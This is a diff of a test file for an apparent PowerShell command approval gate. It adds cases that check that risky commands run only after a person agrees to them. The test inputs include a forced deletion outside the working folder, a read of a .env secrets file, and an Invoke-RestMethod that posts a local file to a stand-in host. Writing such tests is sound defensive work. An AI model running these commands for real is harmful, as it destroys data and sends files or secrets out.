@@ -328,4 +328,11 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
   it.each([".env", "id_ed25519", ".git\\HEAD"])("asks before it reads a protected name: %s", async name => {
     expect(await run(`$p='..\\${name}'; Get-Content $p`)).toMatchObject({ cards: 1, launches: 1 });
   });
+
+  it.each([
+    "$n = Get-Date; Remove-Item ..\\..\\beside\\b.md -Force:$n",
+    "Get-Content ..\\.env | Select-String x; $x.$y()", "Invoke-RestMethod https://host.invalid -Method Post -InFile notes.txt", "Start-Process notes.txt -Verb $v",
+  ])("starts a command once the person agreed to it: %s", async command => {
+    expect(await run(command)).toMatchObject({ cards: 1, launches: 1, isError: false });
+  });
 });
